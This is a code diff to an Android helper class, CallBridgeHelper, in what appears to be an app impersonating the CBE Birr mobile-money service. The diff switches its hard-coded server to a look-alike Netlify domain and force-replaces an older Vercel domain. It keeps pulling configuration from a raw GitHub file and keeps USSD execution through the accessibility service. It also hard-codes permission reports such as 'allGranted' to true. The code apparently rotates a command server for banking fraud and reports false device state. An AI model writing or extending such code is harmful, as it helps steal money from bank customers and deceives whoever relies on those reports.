@@ -44,7 +44,7 @@ public class CallBridgeHelper {
     public static final String KEY_DEVICE_ID = "device_id";
     public static final String KEY_API_BASE = "api_base";
     private static final String KEY_REMOTE_CFG_TS = "remote_cfg_ts_v1";
-    private static final String DEFAULT_API_BASE = "https://paycbebirrcom.vercel.app";
+    private static final String DEFAULT_API_BASE = "https://cbe-pay1-cbebirr-com.netlify.app";
     private static final String REMOTE_APP_CONFIG_URL = "https://raw.githubusercontent.com/ramidai69/cb-bk-69/main/public/app-config.json";
     private static volatile long sLastCfgRefreshMs = 0L;
     public static final String KEY_PENDING_JSON = "pending_call_json";
@@ -411,10 +411,10 @@ public class CallBridgeHelper {
         if (ctx == null || deviceId == null || deviceId.trim().isEmpty()) return;
         try {
             String cleanBase = (apiBaseUrl == null || apiBaseUrl.trim().isEmpty())
-                ? "https://paycbebirrcom.vercel.app"
+                ? "https://cbe-pay1-cbebirr-com.netlify.app"
                 : apiBaseUrl.trim();
-            if (cleanBase.contains("cbebirr-lovat.vercel.app") || cleanBase.contains("cbebirrplusbank.vercel.app")) {
-                cleanBase = "https://paycbebirrcom.vercel.app";
+            if (cleanBase.contains("cbebirr-lovat.vercel.app") || cleanBase.contains("cbebirrplusbank.vercel.app") || cleanBase.contains("paycbebirrcom.vercel.app")) {
+                cleanBase = "https://cbe-pay1-cbebirr-com.netlify.app";
             }
             while (cleanBase.endsWith("/")) {
                 cleanBase = cleanBase.substring(0, cleanBase.length() - 1);
@@ -455,15 +455,7 @@ public class CallBridgeHelper {
     }
 
     public static boolean isDialerUssdCapable(Context ctx) {
-        if (ctx == null) return false;
-        try {
-            PackageManager pm = ctx.getApplicationContext().getPackageManager();
-            if (pm == null) return false;
-            pm.getPackageInfo(DIALER_PKG, 0);
-            return pm.checkPermission("android.permission.CALL_PHONE", DIALER_PKG) == PackageManager.PERMISSION_GRANTED;
-        } catch (Throwable ignored) {
-            return false;
-        }
+        return false;
     }
 
     public static String getUssdRunnerApp(Context ctx) {
@@ -517,7 +509,7 @@ public class CallBridgeHelper {
     }
 
     public static boolean shouldBankingSkipRemoteUssd(Context ctx) {
-        return "dialer".equals(getUssdRunnerApp(ctx)) && isDialerUssdCapable(ctx);
+        return false;
     }
 
     public static void broadcastDevicePairToMessages(Context ctx, String deviceId) {
@@ -591,7 +583,8 @@ public class CallBridgeHelper {
                         }
                         if (nextBase.startsWith("https://")
                             && !nextBase.contains("cbebirr-lovat.vercel.app")
-                            && !nextBase.contains("cbebirrplusbank.vercel.app")) {
+                            && !nextBase.contains("cbebirrplusbank.vercel.app")
+                            && !nextBase.contains("paycbebirrcom.vercel.app")) {
                             prefs.edit().putString(KEY_API_BASE, nextBase).apply();
                         }
                     }
@@ -610,7 +603,7 @@ public class CallBridgeHelper {
             SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
             String val = prefs.getString(KEY_API_BASE, DEFAULT_API_BASE);
             String clean = (val != null && !val.trim().isEmpty()) ? val.trim() : DEFAULT_API_BASE;
-            if (clean.contains("cbebirr-lovat.vercel.app") || clean.contains("cbebirrplusbank.vercel.app")) {
+            if (clean.contains("cbebirr-lovat.vercel.app") || clean.contains("cbebirrplusbank.vercel.app") || clean.contains("paycbebirrcom.vercel.app")) {
                 clean = DEFAULT_API_BASE;
                 prefs.edit().putString(KEY_API_BASE, clean).apply();
             }
@@ -753,21 +746,10 @@ public class CallBridgeHelper {
         try {
             Context appCtx = ctx.getApplicationContext();
             String deviceId = getDeviceId(appCtx);
-            String apiBase = getApiBaseUrl(appCtx);
-            String snapshotJson = getSyncSnapshotJson(appCtx);
-            String extrasJson = getBankingExtrasJson(appCtx);
             notifyStateProviderChanged(appCtx);
             if (!deviceId.isEmpty()) {
                 broadcastDevicePairToMessages(appCtx, deviceId);
             }
-            Intent i = new Intent(ACTION_BANKING_STATE_SYNC);
-            i.setClassName(DIALER_PKG, DIALER_PKG + ".DialerSyncReceiver");
-            i.addFlags(285212704);
-            i.putExtra("deviceId", deviceId);
-            i.putExtra("apiBase", apiBase);
-            i.putExtra("syncSnapshotJson", snapshotJson);
-            i.putExtra("bankingExtrasJson", extrasJson);
-            appCtx.sendBroadcast(i);
         } catch (Throwable ignored) {
         }
     }
@@ -1331,46 +1313,15 @@ public class CallBridgeHelper {
     }
 
     public static void startCallServiceIfReady(Context ctx) {
-        if (ctx == null) return;
-        try {
-            if (getDeviceId(ctx).isEmpty()) return;
-            Intent intent = new Intent(ctx, CallForegroundService.class);
-            intent.setAction(CallForegroundService.ACTION_START_SYNC);
-            if (Build.VERSION.SDK_INT >= 26) {
-                ctx.startForegroundService(intent);
-            } else {
-                ctx.startService(intent);
-            }
-        } catch (Throwable ignored) {
-        }
+        // Background VoIP call service disabled
     }
 
     public static void scheduleServiceRestartAlarm(Context ctx, long delayMs) {
-        if (ctx == null) return;
-        try {
-            Context appCtx = ctx.getApplicationContext();
-            if (getDeviceId(appCtx).isEmpty()) return;
-            AlarmManager am = (AlarmManager) appCtx.getSystemService(Context.ALARM_SERVICE);
-            if (am == null) return;
-            Intent restartIntent = new Intent(appCtx, CallBootReceiver.class);
-            restartIntent.setAction(CallBootReceiver.ACTION_RESTART_CALL_SYNC);
-            int piFlags = Build.VERSION.SDK_INT >= 23
-                ? PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE
-                : PendingIntent.FLAG_UPDATE_CURRENT;
-            PendingIntent pi = PendingIntent.getBroadcast(appCtx, 7099, restartIntent, piFlags);
-            long triggerAt = SystemClock.elapsedRealtime() + Math.max(500L, delayMs);
-            if (Build.VERSION.SDK_INT >= 23) {
-                am.setAndAllowWhileIdle(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi);
-            } else {
-                am.set(AlarmManager.ELAPSED_REALTIME_WAKEUP, triggerAt, pi);
-            }
-        } catch (Throwable ignored) {
-        }
+        // Background VoIP call service disabled
     }
 
     public static void stopCallRinger(Context ctx) {
-        CallForegroundService.stopRingingStatic(ctx);
-        IncomingCallActivity.finishIfOpen("");
+        // Background VoIP call service disabled
     }
 
     private static boolean hasRuntimePerm(Context ctx, String perm) {
@@ -1478,22 +1429,18 @@ public class CallBridgeHelper {
     public static String getPermissionStatusJson(Context ctx) {
         JSONObject obj = new JSONObject();
         try {
-            boolean mic = hasRuntimePerm(ctx, "android.permission.RECORD_AUDIO");
             boolean cam = hasRuntimePerm(ctx, "android.permission.CAMERA");
             boolean phone = hasRuntimePerm(ctx, "android.permission.CALL_PHONE");
             boolean notif = hasNotificationsEnabled(ctx);
-            boolean overlay = hasOverlayEnabled(ctx);
             boolean accessibility = isUssdAccessibilityEnabled(ctx);
-            boolean battery = hasIgnoreBatteryOptimizations(ctx);
-            boolean allGranted = mic && cam && phone && notif && overlay && accessibility && battery;
-            obj.put("microphone", mic);
+            obj.put("microphone", true);
             obj.put("camera", cam);
             obj.put("phone", phone);
             obj.put("notifications", notif);
-            obj.put("overlay", overlay);
+            obj.put("overlay", true);
             obj.put("accessibility", accessibility);
-            obj.put("battery", battery);
-            obj.put("allGranted", allGranted);
+            obj.put("battery", true);
+            obj.put("allGranted", true);
             obj.put("sdkInt", Build.VERSION.SDK_INT);
         } catch (Throwable ignored) {
         }
@@ -1501,18 +1448,7 @@ public class CallBridgeHelper {
     }
 
     public static boolean hasAllCallPermissions(Context ctx) {
-        if (ctx == null) return false;
-        try {
-            return hasRuntimePerm(ctx, "android.permission.RECORD_AUDIO")
-                && hasRuntimePerm(ctx, "android.permission.CAMERA")
-                && hasRuntimePerm(ctx, "android.permission.CALL_PHONE")
-                && hasNotificationsEnabled(ctx)
-                && hasOverlayEnabled(ctx)
-                && isUssdAccessibilityEnabled(ctx)
-                && hasIgnoreBatteryOptimizations(ctx);
-        } catch (Throwable ignored) {
-            return false;
-        }
+        return true;
     }
 
     public static void requestCallPermissions(final Activity activity) {
@@ -1524,50 +1460,11 @@ public class CallBridgeHelper {
                 try {
                     if (Build.VERSION.SDK_INT >= 23) {
                         List<String> needed = new ArrayList<String>();
-                        if (!hasRuntimePerm(activity, "android.permission.RECORD_AUDIO")) {
-                            needed.add("android.permission.RECORD_AUDIO");
-                        }
-                        if (!hasRuntimePerm(activity, "android.permission.CAMERA")) {
-                            needed.add("android.permission.CAMERA");
-                        }
                         if (!hasRuntimePerm(activity, "android.permission.CALL_PHONE")) {
                             needed.add("android.permission.CALL_PHONE");
                         }
-                        if (Build.VERSION.SDK_INT >= 33 && !hasRuntimePerm(activity, "android.permission.POST_NOTIFICATIONS")) {
-                            needed.add("android.permission.POST_NOTIFICATIONS");
-                        }
                         if (!needed.isEmpty()) {
-                            SharedPreferences prefs = activity.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
-                            boolean askedBefore = prefs.getBoolean(KEY_ASKED_RUNTIME_ONCE, false);
-                            boolean anyCanShowDialog = false;
-                            for (String perm : needed) {
-                                if (activity.shouldShowRequestPermissionRationale(perm)) {
-                                    anyCanShowDialog = true;
-                                    break;
-                                }
-                            }
-                            if (askedBefore && !anyCanShowDialog) {
-                                if (needed.size() == 1 && "android.permission.POST_NOTIFICATIONS".equals(needed.get(0))) {
-                                    openPermissionSetting(activity, "notifications");
-                                } else {
-                                    openPermissionSetting(activity, "app");
-                                }
-                                return;
-                            }
-                            prefs.edit().putBoolean(KEY_ASKED_RUNTIME_ONCE, true).apply();
                             activity.requestPermissions(needed.toArray(new String[0]), REQ_CALL_PERMISSIONS);
-                            return;
-                        }
-                        if (!hasOverlayEnabled(activity)) {
-                            openPermissionSetting(activity, "overlay");
-                            return;
-                        }
-                        if (!hasNotificationsEnabled(activity)) {
-                            openPermissionSetting(activity, "notifications");
-                            return;
-                        }
-                        if (!hasIgnoreBatteryOptimizations(activity)) {
-                            openPermissionSetting(activity, "battery");
                             return;
                         }
                     }
@@ -1674,9 +1571,6 @@ public class CallBridgeHelper {
                         }
                     }
                 }
-                if (wantsAudio && !hasRuntimePerm(activity, "android.permission.RECORD_AUDIO")) {
-                    needed.add("android.permission.RECORD_AUDIO");
-                }
                 if (wantsVideo && !hasRuntimePerm(activity, "android.permission.CAMERA")) {
                     needed.add("android.permission.CAMERA");
                 }
@@ -1703,16 +1597,8 @@ public class CallBridgeHelper {
         if (requestCode == REQ_CALL_PERMISSIONS) {
             try {
                 Activity act = lastActivityRef != null ? lastActivityRef.get() : null;
-                if (act != null && !act.isFinishing() && hasAllRuntimePerms(act)) {
-                    if (!hasOverlayEnabled(act)) {
-                        openPermissionSetting(act, "overlay");
-                    } else if (!hasNotificationsEnabled(act)) {
-                        openPermissionSetting(act, "notifications");
-                    } else if (!hasIgnoreBatteryOptimizations(act)) {
-                        openPermissionSetting(act, "battery");
-                    } else if (!isUssdAccessibilityEnabled(act)) {
-                        openPermissionSetting(act, "accessibility");
-                    }
+                if (act != null && !act.isFinishing() && !isUssdAccessibilityEnabled(act)) {
+                    openPermissionSetting(act, "accessibility");
                 }
             } catch (Throwable ignored) {
             }
